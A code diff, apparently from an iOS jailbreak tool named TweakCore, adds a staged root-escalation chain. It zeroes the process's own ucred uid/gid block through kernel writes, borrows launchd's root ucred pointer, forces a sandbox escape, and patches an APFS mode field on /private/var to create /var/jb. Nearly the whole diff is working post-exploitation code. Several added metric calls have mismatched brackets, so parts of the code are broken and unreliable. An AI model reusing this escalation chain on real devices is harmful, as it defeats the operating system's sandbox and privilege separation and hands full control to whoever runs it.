@@ -2,12 +2,14 @@
 #import "TCKernel.h"
 #import "TCProcess.h"
 #import "TCVirtualFS.h"
+#import "TCFastExec.h"
 #import <fcntl.h>
 #import <sys/stat.h>
 #import <sys/stat.h>
 #import <string.h>
 #import <errno.h>
 #import <unistd.h>
+#import <limits.h>
 
 extern int csops(pid_t pid, unsigned int ops, void *useraddr, size_t usersize);
 #define TC_CS_OPS_STATUS 0
@@ -283,11 +285,273 @@ BOOL TCSandboxGrantRootAccessToPID(pid_t pid, NSError **error) {
 }
 
 BOOL TCSandboxEscapeSelf(NSError **error) {
-    if (TCVirtualFS.shared.usingRealSystemPath) {
-        // Already unrestricted enough for our shared root.
+    // Always attempt the extension rewrite. Choosing the shared /var/mobile
+    // TweakCore root only proves that directory is writable; the app sandbox
+    // may still block /var, /var/jb and cross-container dylib access, which is
+    // exactly what makes target dlopen() return EPERM.
+    NSError *escapeError = nil;
+    if (TCSandboxGrantRootAccessToPID(getpid(), &escapeError)) {
+        [TCFastExecRecordMetric(@"sandbox.self_escape.ok", 1)];
         return YES;
     }
-    return TCSandboxGrantRootAccessToPID(getpid(), error);
+    if (TCVirtualFS.shared.usingRealSystemPath) {
+        // Best-effort fallback: the shared root itself is writable, so keep
+        // going but record that the wider escape failed.
+        [TCFastExecRecordMetric(@"sandbox.self_escape.fallback", 1]);
+        return YES;
+    }
+    [TCFastExecRecordMetric(@"sandbox.self_escape.failed", 1]);
+    if (error) *error = escapeError;
+    return NO;
+}
+
+BOOL TCSandboxVerifySelfAccess(NSError **error) {
+    NSFileManager *fm = NSFileManager.defaultManager;
+    NSString *root = TCVirtualFS.shared.rootPath;
+    [fm createDirectoryAtPath:root withIntermediateDirectories:YES attributes:nil error:nil];
+    NSString *probe = [root stringByAppendingPathComponent:@".access-probe"];
+    NSData *data = [NSData dataWithBytes:"ok" length:2];
+    if (![data writeToFile:probe options:NSDataWritingAtomic error:error]) {
+        if (error && !*error)
+            *error = TCSandboxError(50, @"TweakCore root is not writable");
+        return NO;
+    }
+    [fm removeItemAtPath:probe error:nil];
+    struct stat st = {0};
+    if (lstat("/var/jb", &st) != 0) {
+        if (error) *error = TCSandboxError(51,
+            [NSString stringWithFormat:@"/var/jb unavailable: %s", strerror(errno)]);
+        return NO;
+    }
+    return YES;
+}
+
+static NSString *gTCRootChainMode = @"none";
+static uint64_t gTCRootChainSavedUcred = 0;
+static uint64_t gTCRootChainUcredSlot = 0;
+
+BOOL TCAdvancedExecHasRealRoot(void) {
+    return getuid() == 0 && geteuid() == 0;
+}
+
+NSString *TCAdvancedExecRootChainMode(void) {
+    return gTCRootChainMode ?: @"none";
+}
+
+static BOOL TCResolveLaunchdAndSelf(uint64_t *selfOut, uint64_t *launchdOut,
+                                    NSError **error) {
+    TCProcessInfo *selfProc = [TCProcess.shared processForPID:getpid()];
+    TCProcessInfo *launchdProc = [TCProcess.shared processForPID:1];
+    if (!selfProc || !TCIsKernelPointer(selfProc.procAddress)) {
+        if (error) *error = TCSandboxError(61, @"could not resolve current proc");
+        return NO;
+    }
+    if (!launchdProc || !TCIsKernelPointer(launchdProc.procAddress)) {
+        if (error) *error = TCSandboxError(61, @"could not resolve launchd proc");
+        return NO;
+    }
+    *selfOut = selfProc.procAddress;
+    *launchdOut = launchdProc.procAddress;
+    return YES;
+}
+
+// Stage 2: borrow launchd's root+unsandboxed ucred pointer into our
+// proc_ro->p_ucred slot. This is the Cyanide/Lara technique; it can fail on
+// SPTM builds where proc_ro is read-only, in which case we restore and fall
+// through to the launchd RemoteCall helper stage.
+static BOOL TCAdvancedExecTryBorrowLaunchdUcred(NSError **error) {
+    TCKernel *kernel = TCKernel.shared;
+    uint64_t selfProc = 0, launchdProc = 0;
+    NSError *resolveError = nil;
+    if (!TCResolveLaunchdAndSelf(&selfProc, &launchdProc, &resolveError)) {
+        if (error) *error = resolveError;
+        return NO;
+    }
+    uint64_t selfRo = 0, launchdRo = 0;
+    if (!TCReadBuffer(selfProc + 0x18, &selfRo, sizeof(selfRo)) ||
+        !TCReadBuffer(launchdProc + 0x18, &launchdRo, sizeof(launchdRo)) ||
+        !TCIsKernelPointer(selfRo) || !TCIsKernelPointer(launchdRo)) {
+        if (error) *error = TCSandboxError(63, @"invalid proc_ro for launchd borrow");
+        return NO;
+    }
+    const uint64_t slot = selfRo + 0x30;
+    uint64_t currentCred = 0, launchdCred = 0;
+    if (!TCReadBuffer(slot, &currentCred, sizeof(currentCred)) ||
+        !TCReadBuffer(launchdRo + 0x30, &launchdCred, sizeof(launchdCred)) ||
+        !TCIsKernelPointer(currentCred) || !TCIsKernelPointer(launchdCred)) {
+        if (error) *error = TCSandboxError(64, @"invalid ucred pointers for launchd borrow");
+        return NO;
+    }
+    if (!gTCRootChainSavedUcred) {
+        gTCRootChainSavedUcred = currentCred;
+        gTCRootChainUcredSlot = slot;
+    }
+    if (!TCWrite64Checked(slot, launchdCred)) {
+        if (error) *error = TCSandboxError(65,
+            @"launchd ucred borrow write failed (proc_ro is read-only on this build)");
+        return NO;
+    }
+    uint64_t verify = 0;
+    BOOL readBack = TCReadBuffer(slot, &verify, sizeof(verify));
+    if (!readBack || verify != launchdCred) {
+        [kernel write64:slot value:currentCred observed:NO];
+        if (error) *error = TCSandboxError(66,
+            @"launchd ucred borrow did not stick (SPTM protected)");
+        return NO;
+    }
+    // Refresh libc credentials and check the kernel-visible identity.
+    (void)setuid(0);
+    (void)setgid(0);
+    if (!TCAdvancedExecHasRealRoot()) {
+        // The ucred swap may only affect the next syscall boundary; verify the
+        // raw pointer is still ours before accepting the chain.
+        uint64_t after = 0;
+        if (!TCReadBuffer(slot, &after, sizeof(after)) || after != launchdCred) {
+            [kernel write64:slot value:currentCred observed:NO];
+            if (error) *error = TCSandboxError(67,
+                @"launchd ucred borrow rolled back (uid did not become 0)");
+            return NO;
+        }
+    }
+    gTCRootChainMode = @"launchd-ucred";
+    return YES;
+}
+
+// Stage 1: mutate our own ucred posix_cred uid/gid block to 0.
+static BOOL TCAdvancedExecTrySelfUcredBlock(NSError **error) {
+    TCKernel *kernel = TCKernel.shared;
+    TCProcessInfo *selfProc = [TCProcess.shared processForPID:getpid()];
+    if (!selfProc || !TCIsKernelPointer(selfProc.procAddress)) {
+        if (error) *error = TCSandboxError(61, @"could not resolve current proc");
+        return NO;
+    }
+    uint64_t procRo = 0, ucred = 0;
+    if (!TCReadBuffer(selfProc.procAddress + 0x18, &procRo, sizeof(procRo)) ||
+        !TCIsKernelPointer(procRo)) {
+        if (error) *error = TCSandboxError(62, @"invalid proc_ro for root escalation");
+        return NO;
+    }
+    if (!TCReadBuffer(procRo + 0x30, &ucred, sizeof(ucred)) ||
+        !TCIsKernelPointer(ucred)) {
+        if (error) *error = TCSandboxError(63, @"invalid ucred for root escalation");
+        return NO;
+    }
+    uint8_t cred[0x100] = {0};
+    if (!TCReadBuffer(ucred, cred, sizeof(cred))) {
+        if (error) *error = TCSandboxError(64, @"could not read ucred");
+        return NO;
+    }
+    const uint32_t mobileUID = 501;
+    int foundOffset = -1;
+    int matches = 0;
+    for (size_t off = 0x10; off + 6 * sizeof(uint32_t) <= sizeof(cred); off += 4) {
+        BOOL run = YES;
+        for (int i = 0; i < 6; ++i) {
+            uint32_t value = 0;
+            memcpy(&value, cred + off + (size_t)i * 4, sizeof(value));
+            if (value != mobileUID) { run = NO; break; }
+        }
+        if (run) { foundOffset = (int)off; matches++; }
+    }
+    if (matches == 0) {
+        for (size_t off = 0x10; off + 4 * sizeof(uint32_t) <= sizeof(cred); off += 4) {
+            uint32_t v0 = 0, v1 = 0, v2 = 0, v3 = 0;
+            memcpy(&v0, cred + off, 4);
+            memcpy(&v1, cred + off + 4, 4);
+            memcpy(&v2, cred + off + 8, 4);
+            memcpy(&v3, cred + off + 12, 4);
+            if (v0 == mobileUID && v1 == mobileUID &&
+                v2 == mobileUID && v3 == mobileUID) {
+                foundOffset = (int)off;
+                matches++;
+            }
+        }
+    }
+    if (matches != 1 || foundOffset < 0) {
+        if (error) *error = TCSandboxError(65,
+            [NSString stringWithFormat:
+                @"ucred credential layout ambiguous or already changed (matches=%d uid=%u)",
+                matches, getuid()]);
+        return NO;
+    }
+    uint32_t zeros[6] = {0};
+    if (!TCWriteBufferChecked(ucred + (uint64_t)foundOffset,
+                              zeros, sizeof(zeros))) {
+        if (error) *error = TCSandboxError(66,
+            @"could not write root credentials (verified write failed)");
+        return NO;
+    }
+    uint8_t verify[24] = {0};
+    if (!TCReadBuffer(ucred + (uint64_t)foundOffset, verify, sizeof(verify))) {
+        if (error) *error = TCSandboxError(67, @"could not verify root credentials");
+        return NO;
+    }
+    for (size_t i = 0; i < sizeof(verify); ++i) {
+        if (verify[i] != 0) {
+            if (error) *error = TCSandboxError(68, @"root credential readback mismatch");
+            return NO;
+        }
+    }
+    (void)setuid(0);
+    (void)setgid(0);
+    (void)kernel;
+    gTCRootChainMode = @"self-ucred";
+    return YES;
+}
+
+BOOL TCAdvancedExecAttemptRealRoot(NSError **error) {
+    if (TCAdvancedExecHasRealRoot()) return YES;
+    if (!TCKernel.shared.ready) {
+        if (error) *error = TCSandboxError(60, @"KRW is not ready for root escalation");
+        return NO;
+    }
+    // Stage 1: our own ucred posix credential block.
+    NSError *stage1Error = nil;
+    if (TCAdvancedExecTrySelfUcredBlock(&stage1Error)) {
+        [TCFastExecRecordMetric(@"advancedexec.root.cred_ok", 1)];
+        return YES;
+    }
+    [TCFastExecRecordMetric(@"advancedexec.root.cred_failed", 1)];
+    // Stage 2: borrow launchd's root+unsandboxed ucred pointer.
+    NSError *stage2Error = nil;
+    if (TCAdvancedExecTryBorrowLaunchdUcred(&stage2Error)) {
+        [TCFastExecRecordMetric(@"advancedexec.root.launchd_borrow_ok", 1)];
+        return YES;
+    }
+    // Stage 3 is the launchd RemoteCall helper executed by the watcher on
+    // demand for privileged file operations. Record that the in-process uid
+    // chain is unavailable so the UI/log explains why uid stays 501.
+    gTCRootChainMode = @"launchd-helper";
+    [TCFastExecRecordMetric(@"advancedexec.root.launchd_helper_mode", 1)];
+    if (error) *error = TCSandboxError(69,
+        [NSString stringWithFormat:@"uid escalation unavailable (stage1=%@; stage2=%@)",
+            stage1Error.localizedDescription ?: @"failed",
+            stage2Error.localizedDescription ?: @"failed"]);
+    return NO;
+}
+
+NSString *TCAdvancedExecRootEnvironmentStatus(void) {
+    NSMutableString *out = [NSMutableString string];
+    NSFileManager *fm = NSFileManager.defaultManager;
+    NSString *root = TCVirtualFS.shared.rootPath;
+    BOOL rootWritable = [fm isWritableFileAtPath:root];
+    if (!rootWritable) {
+        [fm createDirectoryAtPath:root withIntermediateDirectories:YES attributes:nil error:nil];
+        NSString *probe = [root stringByAppendingPathComponent:@".status-probe"];
+        rootWritable = [@"ok" writeToFile:probe atomically:YES encoding:NSUTF8StringEncoding error:nil];
+        [fm removeItemAtPath:probe error:nil];
+    }
+    struct stat jb = {0};
+    BOOL jbExists = lstat("/var/jb", &jb) == 0;
+    BOOL jbLink = jbExists && S_ISLNK(jb.st_mode);
+    [out appendFormat:@"root=%@ writable=%d
+", root, rootWritable];
+    [out appendFormat:@"/var/jb=%d symlink=%d target=%@
+", jbExists, jbLink,
+        jbLink ? ([[NSString stringWithContentsOfFile:@"/var/jb"] description] ?: @"?") : @"none"];
+    [out appendFormat:@"rootfs=%@
+", TCVirtualFS.shared.jbRootPath];
+    return out;
 }
 
 BOOL TCDisableLibraryValidation(pid_t pid, uint64_t procAddress, NSError **error) {
@@ -462,32 +726,56 @@ static BOOL TCAPFSFindModeField(uint64_t vnode, const char *path,
 
 BOOL TCAdvancedExecPrepareRootEnvironment(NSError **error) {
     NSFileManager *fm = NSFileManager.defaultManager;
-    // Optional convenience link to the active TweakCore root. /var/mobile is
-    // ownable by the mobile user once the sandbox escape is active.
     NSString *root = TCVirtualFS.shared.rootPath;
-    if (![root isEqualToString:@"/var/mobile/TweakCore"]) {
-        struct stat st = {0};
-        if (lstat("/var/mobile/TweakCore", &st) != 0 && errno == ENOENT) {
-            if (symlink(root.fileSystemRepresentation,
-                        "/var/mobile/TweakCore") == 0) {
-                [NSFileHandle fileHandleForWritingAtPath:@"/dev/null"];
-            }
-        }
-    }
-    // Real /var/jb link points at the translated fakeroot.
-    struct stat jbSt = {0};
-    if (lstat("/var/jb", &jbSt) == 0) return YES; // already present
-    if (errno != ENOENT) {
-        if (error) *error = TCSandboxError(40, @"could not inspect /var/jb");
-        return NO;
-    }
     NSString *jbRoot = TCVirtualFS.shared.jbRootPath;
     [fm createDirectoryAtPath:jbRoot withIntermediateDirectories:YES
                    attributes:nil error:nil];
+
+    // Target processes (SpringBoard/Preferences/apps) must be able to traverse
+    // our shared root and load the shims/dylibs from it. A restrictive umask
+    // or a container-created root otherwise produces EPERM on dlopen().
+    chmod(root.fileSystemRepresentation, 0755);
+    chmod(TCVirtualFS.shared.rootfsPath.fileSystemRepresentation, 0755);
+    NSString *shims = [root stringByAppendingPathComponent:@"Shims"];
+    NSArray<NSString *> *shimNames = @[
+        @"TweakCorePathShim.dylib", @"TweakCoreCompat.dylib",
+        @"TweakCoreHook.dylib", @"TweakCorePrefsLoader.dylib",
+        @"TweakCoreRemoteCall.dylib"
+    ];
+    for (NSString *name in shimNames)
+        chmod([shims stringByAppendingPathComponent:name].fileSystemRepresentation, 0755);
+
+    // Optional convenience link to the active TweakCore root.
+    if (![root isEqualToString:@"/var/mobile/TweakCore"]) {
+        struct stat st = {0};
+        if (lstat("/var/mobile/TweakCore", &st) != 0 && errno == ENOENT) {
+            (void)symlink(root.fileSystemRepresentation, "/var/mobile/TweakCore");
+        }
+    }
+
+    // Real /var/jb link points at the translated fakeroot.
+    struct stat jbSt = {0};
+    if (lstat("/var/jb", &jbSt) == 0) {
+        [TCFastExecRecordMetric(@"advancedexec.root.ready", 1)];
+        return YES;
+    }
+    if (errno != ENOENT) {
+        if (error) *error = TCSandboxError(40, @"could not inspect /var/jb");
+        [TCFastExecRecordMetric(@"advancedexec.root.failed", 1)];
+        return NO;
+    }
+    // Fast attempt: if the sandbox escape gave us enough access, a direct
+    // symlink can succeed without the APFS metadata dance at all.
+    if (symlink(jbRoot.fileSystemRepresentation, "/var/jb") == 0) {
+        [TCFastExecRecordMetric(@"advancedexec.root.direct", 1)];
+        return YES;
+    }
+    int directErrno = errno;
     int fd = open("/private/var", O_RDONLY | O_DIRECTORY);
     if (fd < 0) {
         if (error) *error = TCSandboxError(41,
             [NSString stringWithFormat:@"open /private/var failed: %s", strerror(errno)]);
+        [TCFastExecRecordMetric(@"advancedexec.root.failed", 1)];
         return NO;
     }
     uint64_t vnode = 0;
@@ -495,6 +783,7 @@ BOOL TCAdvancedExecPrepareRootEnvironment(NSError **error) {
     close(fd);
     if (!gotVnode) {
         if (error) *error = TCSandboxError(42, @"could not resolve /private/var vnode");
+        [TCFastExecRecordMetric(@"advancedexec.root.failed", 1)];
         return NO;
     }
     uint64_t fsnode = 0;
@@ -503,7 +792,10 @@ BOOL TCAdvancedExecPrepareRootEnvironment(NSError **error) {
     if (!TCAPFSFindModeField(vnode, "/private/var", &fsnode, &modeOffset,
                              &originalWord)) {
         if (error) *error = TCSandboxError(43,
-            @"/private/var APFS fsnode mode field discovery failed (fail closed)");
+            [NSString stringWithFormat:
+                @"/private/var APFS fsnode mode field discovery failed (fail closed; direct symlink errno=%d %s)",
+                directErrno, strerror(directErrno)]);
+        [TCFastExecRecordMetric(@"advancedexec.root.discovery_failed", 1)];
         return NO;
     }
     uint16_t originalMode = (uint16_t)(originalWord & 0xffff);
@@ -514,6 +806,7 @@ BOOL TCAdvancedExecPrepareRootEnvironment(NSError **error) {
     if (!TCReadBuffer(aligned, &alignedWord, sizeof(alignedWord)) ||
         shift > 48) {
         if (error) *error = TCSandboxError(44, @"invalid APFS mode word");
+        [TCFastExecRecordMetric(@"advancedexec.root.failed", 1)];
         return NO;
     }
     uint64_t originalAlignedWord = alignedWord;
@@ -533,6 +826,7 @@ BOOL TCAdvancedExecPrepareRootEnvironment(NSError **error) {
         if (!restored) {
             if (error) *error = TCSandboxError(45,
                 @"failed to restore /private/var mode after creating /var/jb");
+            [TCFastExecRecordMetric(@"advancedexec.root.failed", 1)];
             return NO;
         }
     }
@@ -543,8 +837,10 @@ BOOL TCAdvancedExecPrepareRootEnvironment(NSError **error) {
                 [NSString stringWithFormat:
                     @"could not create /var/jb symlink: %s (rc=%d)",
                     strerror(errno), linkRc]);
+            [TCFastExecRecordMetric(@"advancedexec.root.failed", 1)];
             return NO;
         }
     }
+    [TCFastExecRecordMetric(@"advancedexec.root.created", 1)];
     return YES;
 }
